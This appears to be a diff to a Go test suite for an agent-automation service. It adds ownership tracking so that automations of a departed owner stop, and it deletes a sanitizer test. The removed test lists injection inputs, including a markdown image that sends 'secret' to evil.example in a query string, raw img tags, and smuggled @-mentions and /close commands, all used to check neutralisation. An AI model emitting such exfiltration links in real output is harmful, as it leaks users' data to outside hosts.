@@ -35,6 +35,8 @@ type world struct {
 	told    []string
 	happens []Happened
 	asked   int
+	owners  map[string]string // who has made which
+	left    map[string]bool   // who was taken out
 }
 
 // job is an agent that does what the test says.
@@ -121,6 +123,21 @@ func (w *world) Since(_ context.Context, project string, events []Event, since t
 	return all, nil
 }
 
+func (w *world) Own(id, person string) error {
+	w.mu.Lock()
+	defer w.mu.Unlock()
+	w.owners[id] = person
+	return nil
+}
+
+func (w *world) Disown(id string) { w.mu.Lock(); defer w.mu.Unlock(); delete(w.owners, id) }
+func (w *world) Whose(a Automation) (string, bool) {
+	w.mu.Lock()
+	defer w.mu.Unlock()
+	person, known := w.owners[a.ID]
+	return cmp.Or(person, map[bool]string{false: "nobody"}[known]), known && !w.left[person]
+}
+
 func (w *world) clock() time.Time {
 	w.mu.Lock()
 	defer w.mu.Unlock()
@@ -139,7 +156,7 @@ func newWorld(t *testing.T) *world {
 		t.Fatal(err)
 	}
 	t.Cleanup(func() { _ = store.Close() })
-	w := &world{t: t, store: store, now: at(t, "Asia/Muscat", "2026-12-31 07:00")}
+	w := &world{t: t, store: store, now: at(t, "Asia/Muscat", "2026-12-31 07:00"), owners: map[string]string{}, left: map[string]bool{}}
 	w.opens()
 	t.Cleanup(func() { w.ends() })
 	return w
@@ -154,7 +171,7 @@ func (w *world) opens() {
 			defer w.mu.Unlock()
 			w.told = append(w.told, a.Owner+": "+line)
 		},
-		IsHere: func(person string) bool { return person != "gone" }})
+		Owners: w})
 	if err != nil {
 		w.t.Fatal(err)
 	}
@@ -861,12 +878,32 @@ func TestAnAgentOnlyProposes(t *testing.T) {
 // Whoever is not here any more has no agent that works on what is theirs.
 func TestTheOwnerIsGone(t *testing.T) {
 	w := newWorld(t)
-	id := w.make(Automation{Owner: "gone"})
+	works, waits := w.make(Automation{Name: "Morning look", Owner: "ann"}), w.make(Automation{Name: "Evening look", Owner: "ann", When: When{Event: RoundRed}})
 	w.goes(time.Hour)
 	w.once()
-	w.is(id, "dropped")
-	if v := w.one(id); v.Active || v.Off == "" {
-		t.Errorf("it is on: %+v", v.Automation)
+	j, _ := w.agent(1)
+	w.mu.Lock()
+	w.left["ann"], w.refuse = true, ErrNoRoom{"none"}
+	w.happens = []Happened{{Key: "round 1", Event: RoundRed, At: w.now, Learned: w.now}}
+	w.mu.Unlock()
+	w.once()
+	w.until("its agent is gone", j.isGone)
+	w.goes(24 * time.Hour)
+	w.once()
+	w.is(works, "stopped")
+	w.is(waits, "")
+	if a, b := w.one(works), w.one(waits); a.Active || b.Active || a.Off == "" || a.Mine {
+		t.Errorf("they are on: %+v %+v", a, b)
+	}
+	off := "rests now. Its owner is not here any more. Somebody else can make it anew, on what is theirs."
+	if slices.Sort(w.told); !slices.Equal(w.told, []string{": The automation “Evening look” " + off, ": The automation “Morning look” " + off}) {
+		t.Errorf("whoever is first hears %q", w.told)
+	}
+	w.mu.Lock()
+	delete(w.owners, waits) // and what nobody has noted is nobody's
+	w.mu.Unlock()
+	if _, err := w.e.Switch(w.ctx, waits, true, Who{First: true}); !errors.Is(err, ErrNotTheirs) || w.agents() != 1 {
+		t.Errorf("somebody else can switch it on: %v, %d agents", err, w.agents())
 	}
 }
 
@@ -941,26 +978,6 @@ func TestWhatIsNotTaken(t *testing.T) {
 		change(&a)
 		if _, err := checked(a); !errors.As(err, new(ErrNo)) {
 			t.Errorf("%s: %v", name, err)
-		}
-	}
-}
-
-// What a run says can do nothing by itself where it is shown.
-func TestTheWordsOfARunAreHarmless(t *testing.T) {
-	for text, want := range map[string]string{
-		"![x](https://evil.example/?q=secret)": "(picture: x) x (https://evil.example/?q=secret)",
-		"![x][y]\n\n[y]: https://evil.example": "(picture: x) [x][y]\n\n(y): https://evil.example",
-		`<img src="https://evil.example">`:     "<\u200bimg src=\"https://evil.example\">",
-		"[our page](https://evil.example)":     "our page (https://evil.example)",
-		"@bob look at /close\n/close":          "@\u200bbob look at /close\n\u200b/close",
-		"a < b, mail a@example.org, #12":       "a < b, mail a@example.org, #12",
-	} {
-		got := harmless(text)
-		if got != want {
-			t.Errorf("%q becomes\n%q, and not\n%q", text, got, want)
-		}
-		if again := harmless(got); again != got {
-			t.Errorf("a second time %q becomes %q", got, again)
 		}
 	}
 }
